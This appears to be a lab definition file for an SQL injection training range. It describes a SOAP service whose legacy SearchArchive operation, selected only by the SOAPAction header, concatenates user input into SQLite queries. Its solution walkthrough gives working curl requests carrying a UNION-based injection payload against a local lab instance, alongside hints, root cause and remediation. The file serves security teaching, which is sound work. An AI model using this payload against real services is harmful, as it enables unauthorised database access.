@@ -1,0 +1,104 @@
+# SOAP-02 — The archive search behind a SOAPAction
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: SOAP-02
+order: 34
+title: The archive search behind a SOAPAction
+category: soap-api
+technique: union
+api: soap
+difficulty: Beginner
+engine: sqlite
+optional: false
+cwe:
+- CWE-89
+summary: Two operations share one message; only the SOAPAction header picks the legacy one.
+scenario: 'InventoryService has Search and SearchArchive. Both take the same <code>inv:Search</code> element, so the body
+  alone cannot tell them apart: the <code>SOAPAction</code> header does. Search binds its term; the legacy SearchArchive,
+  which partners rarely call, concatenates it. This lab instance runs on SQLite.'
+objective: Make the archive search return this lab instance's marker string, <code>{marker}</code>, from the database.
+application:
+  feature: soap.inventory.search_archive
+  feature_name: Supplier SOAP InventoryService SearchArchive
+  route: POST /soap/InventoryService (SOAPAction …#SearchArchive)
+  parameter: term (SOAP body element)
+  query_context: String literal inside LIKE '%…%'; 3 columns; SQLite
+  verbose_errors: false
+  entry_point: /soap/InventoryService
+completion:
+  validator: marker_row
+  condition: The archive search returned the instance's marker string.
+  evidence: The cells of the archive query's rows are checked for this instance's random marker.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- UNI-01 helps.
+learning_objectives:
+- Use the SOAPAction header (SOAP 1.1) to choose between operations that share a message.
+- Count columns and UNION on SQLite.
+accounts: []
+hints:
+- In the WSDL, which two operations use the same input element? What differs in their bindings?
+- Send the same <code>inv:Search</code> body with each SOAPAction and add a quote to the term.
+- Three columns. SQLite comments start with <code>--</code>.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the service answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'In the WSDL, Search and SearchArchive both take <code>inv:Search</code>; their bindings differ only in <code>soapAction</code>.
+      With the Search action, a quote is just text:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#Search"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:Search><inv:term>Aurevo'</inv:term></inv:Search></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'The same body with the SearchArchive action makes a fault: this operation builds its SQL from the term.'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#SearchArchive"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:Search><inv:term>Aurevo'</inv:term></inv:Search></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Three columns come back (sku, name, brand). Put the marker in the first one:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#SearchArchive"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:Search><inv:term>zzz' UNION SELECT '{marker}',NULL,NULL--</inv:term></inv:Search></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: The marker comes back as a product's <code>sku</code>. Solved.
+source_to_sink:
+- 'Source: term (SOAP body element) — sent to POST /soap/InventoryService with SOAPAction …#SearchArchive.'
+- 'Feature: Supplier SOAP InventoryService SearchArchive.'
+- The SOAPAction header, not the body element, selects SearchArchive; without it the body goes to Search.
+- While this lab runs in vulnerable mode the service dispatches to archive_search() in vulnerable/api_soap.py; otherwise
+  the parameterised product_search() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal inside LIKE ''%…%''; 3 columns) and executed by Database.raw()
+  on SQLite 3, as this lab''s own least-privilege account.'
+- 'Observed: The archive search returned the instance''s marker string.'
+root_cause: 'The legacy operation builds its SQL statement by inserting the term directly into the query text. Because two
+  operations share one message, a scanner that only varies the body never reaches the second one: the SOAPAction header
+  is part of the input.'
+remediation: 'Keep the SQL text fixed and bind the term (with the wildcards in the value), as product_search() in repositories/api.py
+  does for both operations. Retire legacy operations instead of hiding them behind a SOAPAction. Defence in depth: a least-privilege
+  database account per application, statement timeouts and generic faults.'
+engine_notes: SQLite has no information_schema; <code>sqlite_master</code> lists the tables. UNION columns are dynamically
+  typed, so a text literal fits any column.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the SQLite 3 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-SOAP-02
+  vulnerable: nexamart.storefront.vulnerable.api_soap.archive_search
+  secure: nexamart.storefront.repositories.api.product_search
+regression_test: tests/test_labs.py::x_soap02
